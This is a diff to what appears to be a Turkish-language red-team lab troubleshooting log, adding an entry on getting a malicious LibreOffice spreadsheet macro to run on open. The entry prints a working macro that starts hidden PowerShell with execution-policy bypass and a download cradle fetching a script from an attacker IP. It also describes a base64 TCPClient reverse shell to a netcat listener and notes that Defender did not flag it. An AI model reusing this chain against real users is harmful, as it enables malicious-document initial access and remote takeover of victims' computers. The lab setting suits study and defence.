@@ -133,6 +133,34 @@ shutdown.exe /r /t 0 /f`. Boot sonrası konsol düzgün render etti (342 KB ger�
 de "kurban internete çıkmasın" şartı sağlanır.
 **Durum:** ✅ Çözüldü (soğuk reboot; veri/servis kaybı yok).
 
+### #L8 — LibreOffice makro açılışta çalışıyor ama shell gelmiyor → `Shell()` bozuk, `WScript.Shell` çözdü   [Faz 2]  ✅
+**Belirti:** `.ods` açılıp "Enable Macros" denince (veya IDE'de F5) reverse shell Kali `nc 4443`'e düşmüyordu.
+**Adım adım izolasyon (bu sıra raporda çok değerli):**
+1. Payload doğru mu? Makrodaki base64 çözüldü → `TCPClient('192.168.4.155',4443)` düz reverse shell. ✅
+2. Payload+ağ+nc çalışıyor mu? Aynı payload'ı kurbanda **doğrudan** (`powershell -EncodedCommand`)
+   çalıştırdım → `nc`'ye `PS>` düştü. ✅ Yani payload, ağ, dinleyici sağlam.
+3. Defender mı? `Get-MpThreatDetection` + Defender Operational log → **tespit/blok YOK**. AMSI engellemiyor.
+4. Olay bağlama mı? `content.xml`: `dom:load → Module1.OnOpen, location=document` → **doğru**. Makro dosyada.
+5. Makro tetikleniyor mu? Makroya `MsgBox Environ("SystemRoot")` → **kutu çıktı, `C:\Windows`** → makro
+   çalışıyor, Windows'tayız, powershell yolu doğru. (Not: bir başka AI "Kali'de/Linux'ta açıyorsun,
+   `powershell.exe` yok" dedi — ama biz Windows kurbandayız, geçerli değildi.)
+6. `Shell()` mı? İlk şüphe: `Shell()` 852 karakterlik base64 argümanını yutuyor. Kısa **download cradle**'a
+   (`IEX(...DownloadString)`) çevirdim → **yine gelmedi**. Cradle'ı **doğrudan** (Start-Process) çalıştırdım
+   → `shran.txt` oluştu + `4443 Established` → **cradle mükemmel çalışıyor.** Demek suçlu tek şey: LibreOffice
+   Basic **`Shell()` bu Windows kurulumunda harici process başlatamıyor** (sessiz başarısız, Basic hatası yok).
+**ÇÖZÜM:** Makroda `Shell()` yerine **`WScript.Shell.Run`** (Windows COM):
+```basic
+Dim oShell As Object
+sCmd = "powershell.exe -w hidden -ep bypass -nop -c IEX(New-Object Net.WebClient).DownloadString('http://192.168.4.155:8000/sh.ps1')"
+oShell = CreateObject("WScript.Shell")
+oShell.Run sCmd, 0, False
+```
+→ Dosya açılışında makro `WScript.Shell` ile powershell'i başlattı, cradle sh.ps1'i çekip çalıştırdı,
+reverse shell `nc 4443`'e bağlandı. **TAM ZİNCİR ÇALIŞIYOR.** ✅
+**Ek ders:** Payload'ı makroya gömmek yerine **cradle (T1105)** kullanmak hem `Shell` limitini aşar hem
+daha gerçekçi. Kali'de `sh.ps1` + `python3 -m http.server 8000` gerekli.
+**Durum:** ✅ Çözüldü (WScript.Shell + cradle). Bkz. `artifacts/red/macro/libreoffice-macro.md`.
+
 ### #L4 — vmrun guest exec tuzakları   [tüm fazlar / otomasyon notu]  ✅
 **Belirti:** `runProgramInGuest` ile inline karmaşık komutlar exit 2/1 veriyor, çıktı dosyası oluşmuyor.
 **Neden/çözüm:**
